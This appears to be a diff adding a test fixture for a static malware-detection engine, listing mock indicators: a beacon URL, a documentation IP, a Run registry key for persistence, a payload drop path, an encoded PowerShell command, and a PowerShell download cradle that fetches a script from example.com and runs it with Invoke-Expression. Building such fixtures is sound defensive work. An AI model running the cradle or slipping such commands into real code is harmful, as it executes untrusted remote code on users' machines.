@@ -1,0 +1,8 @@
+STATIC_ENGINE_TEST_MARKER_7F3A9C
+Contact: analyst@example.com
+Beacon URL: http://example.com/gate.php
+Server IP: 203.0.113.45
+Registry: HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run
+Drop path: C:\Users\Public\payload_test.exe
+Command: powershell.exe -NoProfile -EncodedCommand AAAA
+Cradle: (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1') | Invoke-Expression
